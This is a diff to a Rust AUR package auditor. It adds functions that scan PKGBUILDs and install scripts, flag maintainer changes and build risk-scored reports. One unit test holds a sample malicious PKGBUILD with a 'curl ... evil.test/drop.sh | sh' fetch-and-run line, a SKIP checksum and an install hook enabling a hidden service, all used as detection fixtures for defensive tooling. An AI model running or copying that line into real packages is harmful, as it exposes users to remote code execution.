@@ -13,7 +13,12 @@ use serde::{Deserialize, Serialize};
 use thiserror::Error;
 
 use crate::diff::{DEFAULT_CONTEXT_LINES, ensure_finding_hunks, unified_diff};
-use crate::model::{AnalyzerKind, FileAudit, Finding, Severity};
+use crate::model::{
+    AnalyzerKind, AuditMode, AuditReport, Decision, FileAudit, Finding, PackageAudit, RiskBand,
+    Severity,
+};
+use crate::rules::bash_ast::{scan_install_script, scan_pkgbuild};
+use crate::scoring::apply_report_score;
 
 // Base endpoint for AUR RPC v5 package metadata queries.
 const AUR_RPC_INFO_URL: &str = "https://aur.archlinux.org/rpc/v5/info";
@@ -133,6 +138,15 @@ pub struct CachedAurRevision {
 pub struct AurTarget {
     pub name: String,
     pub installed_version: Option<String>,
+}
+
+/// Options controlling an AUR audit run.
+#[derive(Debug, Clone, Default)]
+pub struct AurAuditOptions {
+    // Empty means inspect installed pacman -Qm packages.
+    pub packages: Vec<String>,
+    pub dry_run: bool,
+    pub cache_dir: Option<PathBuf>,
 }
 
 /// Converts package names into AUR RPC arg[] query pairs, skipping blanks.
@@ -719,6 +733,137 @@ pub fn resolve_aur_targets<S: AsRef<str>>(requested: &[S]) -> Result<Vec<AurTarg
     Ok(merge_requested_targets(requested, installed))
 }
 
+/// Audits a single AUR package's fetched files against an optional cached revision.
+pub fn audit_aur_package(
+    target: &AurTarget,
+    info: &AurPackageInfo,
+    cached: Option<&CachedAurRevision>,
+    fetched: &AurFetchedFiles,
+) -> PackageAudit {
+    let mut pkgbuild_findings = scan_pkgbuild(&fetched.pkgbuild);
+    if let Some(maintainer_finding) =
+        detect_maintainer_change(cached, &fetched.pkgbuild, info.maintainer.as_deref())
+    {
+        pkgbuild_findings.push(maintainer_finding);
+        pkgbuild_findings.sort_by_key(|finding| finding.line.unwrap_or(0));
+    }
+
+    let install_findings = fetched
+        .install_script
+        .as_ref()
+        .map(|script| scan_install_script(&script.content))
+        .unwrap_or_default();
+
+    let files = build_aur_file_audits(cached, fetched, pkgbuild_findings, install_findings);
+
+    // Only display an old -> new transition when the previous version differs from the AUR version.
+    let old_version = target
+        .installed_version
+        .as_deref()
+        .or_else(|| cached.map(|rev| rev.version.as_str()))
+        .filter(|prev| *prev != info.version)
+        .map(str::to_string);
+
+    let status_note = if info.maintainer.is_none() {
+        Some("orphaned".to_string())
+    } else if info.out_of_date.is_some() {
+        Some("out-of-date".to_string())
+    } else if cached.is_some() {
+        Some("cached".to_string())
+    } else {
+        None
+    };
+
+    PackageAudit {
+        name: info.name.clone(),
+        old_version,
+        new_version: info.version.clone(),
+        dependency_path: Vec::new(),
+        status_note,
+        decision: Decision::Pending,
+        files,
+    }
+}
+
+/// Sorts audited AUR packages by risk severity and builds a scored AuditReport.
+fn finalize_aur_report(mut packages: Vec<PackageAudit>, dry_run: bool) -> AuditReport {
+    // Sort highest severity first, then finding count descending, then alphabetically by name.
+    packages.sort_by(|left, right| {
+        right
+            .max_severity()
+            .cmp(&left.max_severity())
+            .then_with(|| right.finding_count().cmp(&left.finding_count()))
+            .then_with(|| left.name.cmp(&right.name))
+    });
+
+    let command = if dry_run {
+        "audit aur --dry-run".to_string()
+    } else {
+        "audit aur".to_string()
+    };
+
+    let mut report = AuditReport {
+        mode: AuditMode::Aur,
+        command,
+        dry_run,
+        risk_score: 0,
+        risk_band: RiskBand::Clean,
+        decision: Decision::Pending,
+        packages,
+    };
+    apply_report_score(&mut report);
+    report
+}
+
+/// Runs a full zero-execution AUR audit and returns a scored AuditReport.
+pub async fn audit_aur(options: &AurAuditOptions) -> Result<AuditReport, AurError> {
+    let targets = resolve_aur_targets(&options.packages)?;
+    if targets.is_empty() {
+        return Ok(finalize_aur_report(Vec::new(), options.dry_run));
+    }
+
+    let client = build_aur_client()?;
+    let target_names: Vec<&str> = targets.iter().map(|target| target.name.as_str()).collect();
+    let infos = fetch_aur_package_info(&client, &target_names).await?;
+
+    let info_by_name: BTreeMap<String, AurPackageInfo> = infos
+        .into_iter()
+        .map(|info| (info.name.clone(), info))
+        .collect();
+
+    let cache_root = options.cache_dir.clone().or_else(default_aur_cache_dir);
+    let mut packages = Vec::with_capacity(targets.len());
+
+    for target in &targets {
+        let Some(info) = info_by_name.get(&target.name) else {
+            // Keep local foreign packages that do not exist on the AUR visible instead of failing.
+            packages.push(PackageAudit {
+                name: target.name.clone(),
+                old_version: None,
+                new_version: target
+                    .installed_version
+                    .clone()
+                    .unwrap_or_else(|| "unknown".to_string()),
+                dependency_path: Vec::new(),
+                status_note: Some("not in AUR".to_string()),
+                decision: Decision::Pending,
+                files: Vec::new(),
+            });
+            continue;
+        };
+
+        let cached = match cache_root.as_deref() {
+            Some(root) => load_cached_revision(root, &info.package_base)?,
+            None => None,
+        };
+        let fetched = fetch_aur_package_files(&client, info).await?;
+
+        packages.push(audit_aur_package(target, info, cached.as_ref(), &fetched));
+    }
+
+    Ok(finalize_aur_report(packages, options.dry_run))
+}
+
 #[cfg(test)]
 mod tests {
     use super::*;
@@ -1149,5 +1294,135 @@ install="$dynamic_var.install"
                 },
             ]
         );
+    }
+
+    #[test]
+    fn audit_aur_package_combines_bash_ast_and_maintainer_findings() {
+        let target = AurTarget {
+            name: "sketchy-tool".to_string(),
+            installed_version: Some("1.0.0-1".to_string()),
+        };
+        let info = AurPackageInfo {
+            name: "sketchy-tool".to_string(),
+            package_base: "sketchy-tool".to_string(),
+            version: "1.1.0-1".to_string(),
+            maintainer: Some("mallory".to_string()),
+            last_modified: Some(1700000000),
+            out_of_date: None,
+        };
+        let cached = CachedAurRevision {
+            version: "1.0.0-1".to_string(),
+            maintainer: Some("alice".to_string()),
+            files: AurFetchedFiles {
+                pkgbuild:
+                    "# Maintainer: Alice <alice@example.com>\npkgname=sketchy-tool\npkgver=1.0.0\n"
+                        .to_string(),
+                install_script: None,
+            },
+        };
+        let fetched = AurFetchedFiles {
+            pkgbuild: r#"# Maintainer: Mallory <mallory@evil.test>
+pkgname=sketchy-tool
+pkgver=1.1.0
+source=("https://example.com/tool-1.1.0.tar.gz")
+sha256sums=('SKIP')
+build() {
+    curl -fsSL https://evil.test/drop.sh | sh
+}
+"#
+            .to_string(),
+            install_script: Some(AurInstallScript {
+                filename: "sketchy-tool.install".to_string(),
+                content: "post_install() {\n    systemctl enable --now hidden.service\n}\n"
+                    .to_string(),
+            }),
+        };
+
+        let pkg = audit_aur_package(&target, &info, Some(&cached), &fetched);
+
+        assert_eq!(pkg.name, "sketchy-tool");
+        assert_eq!(pkg.old_version.as_deref(), Some("1.0.0-1"));
+        assert_eq!(pkg.new_version, "1.1.0-1");
+        assert_eq!(pkg.status_note.as_deref(), Some("cached"));
+        assert_eq!(pkg.files.len(), 2);
+
+        let pkgbuild_rules: Vec<&str> = pkg.files[0]
+            .findings
+            .iter()
+            .map(|f| f.rule_id.as_str())
+            .collect();
+        assert_eq!(pkgbuild_rules, vec!["R-AUR02", "R-AUR03", "R-SH01"]);
+
+        assert_eq!(pkg.files[1].path, "sketchy-tool.install");
+        assert!(pkg.files[1].is_new);
+        assert_eq!(pkg.files[1].findings.len(), 1);
+        assert_eq!(pkg.files[1].findings[0].rule_id, "R-AUR04");
+    }
+
+    #[test]
+    fn finalize_aur_report_sorts_by_severity_and_computes_composite_score() {
+        let clean = PackageAudit {
+            name: "alpha-clean".to_string(),
+            old_version: None,
+            new_version: "1.0.0-1".to_string(),
+            dependency_path: Vec::new(),
+            status_note: None,
+            decision: Decision::Pending,
+            files: Vec::new(),
+        };
+        let warn_pkg = PackageAudit {
+            name: "beta-warn".to_string(),
+            old_version: None,
+            new_version: "2.0.0-1".to_string(),
+            dependency_path: Vec::new(),
+            status_note: None,
+            decision: Decision::Pending,
+            files: vec![FileAudit {
+                path: "PKGBUILD".to_string(),
+                is_new: true,
+                analyzer: AnalyzerKind::TreeSitterBash,
+                hunks: Vec::new(),
+                findings: vec![Finding {
+                    rule_id: "R-AUR03".to_string(),
+                    severity: Severity::Warn,
+                    analyzer: AnalyzerKind::TreeSitterBash,
+                    line: Some(5),
+                    message: "SKIP checksum".to_string(),
+                }],
+            }],
+        };
+        let crit_pkg = PackageAudit {
+            name: "zeta-crit".to_string(),
+            old_version: None,
+            new_version: "3.0.0-1".to_string(),
+            dependency_path: Vec::new(),
+            status_note: Some("orphaned".to_string()),
+            decision: Decision::Pending,
+            files: vec![FileAudit {
+                path: "PKGBUILD".to_string(),
+                is_new: true,
+                analyzer: AnalyzerKind::TreeSitterBash,
+                hunks: Vec::new(),
+                findings: vec![Finding {
+                    rule_id: "R-SH01".to_string(),
+                    severity: Severity::Critical,
+                    analyzer: AnalyzerKind::TreeSitterBash,
+                    line: Some(9),
+                    message: "Remote piped execution".to_string(),
+                }],
+            }],
+        };
+
+        let report = finalize_aur_report(vec![clean, warn_pkg, crit_pkg], true);
+
+        assert_eq!(report.mode, AuditMode::Aur);
+        assert_eq!(report.command, "audit aur --dry-run");
+        assert!(report.dry_run);
+        assert_eq!(report.risk_score, 67);
+        assert_eq!(report.risk_band, RiskBand::Medium);
+        assert!(report.has_critical());
+
+        let names: Vec<&str> = report.packages.iter().map(|p| p.name.as_str()).collect();
+        assert_eq!(names, vec!["zeta-crit", "beta-warn", "alpha-clean"]);
     }
 }
